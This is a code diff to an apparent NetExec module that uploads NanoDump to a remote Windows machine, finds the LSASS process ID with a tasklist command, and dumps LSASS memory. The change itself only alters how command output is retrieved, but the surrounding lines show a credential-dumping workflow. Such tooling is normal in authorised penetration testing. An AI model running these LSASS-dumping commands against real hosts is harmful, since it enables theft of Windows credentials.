@@ -108,15 +108,10 @@ class NXCModule:
             except Exception as e:
                 self.context.log.fail(f"Error writing file to remote machine directory {self.remote_tmp_dir}: {e}")
 
-        # apparently SMB exec methods treat the output parameter differently than MSSQL (we use it to display())
-        # if we don't do this, then SMB doesn't actually return the results of commands, so it appears that the
-        # execution fails, which it doesn't
-        display_output = self.context.protocol == "smb"
-        self.context.log.debug(f"Display Output: {display_output}")
         # get LSASS PID via `tasklist`
         command = 'tasklist /v /fo csv | findstr /i "lsass"'
         self.context.log.display(f"Getting LSASS PID via command {command}")
-        p = self.connection.execute(command, display_output)
+        p = self.connection.execute(command, get_output=True)
         self.context.log.debug(f"tasklist Command Result: {p}")
         if not p or p == "None":
             self.context.log.fail("Failed to execute command to get LSASS PID")
@@ -132,7 +127,7 @@ class NXCModule:
         command = f"{self.remote_tmp_dir}{self.nano} --pid {pid} --write {self.remote_tmp_dir}{nano_log_name}"
         self.context.log.display(f"Executing command {command}")
 
-        p = self.connection.execute(command, display_output)
+        p = self.connection.execute(command, get_output=True)
         self.context.log.debug(f"NanoDump Command Result: {p}")
 
         if not p or p == "None":
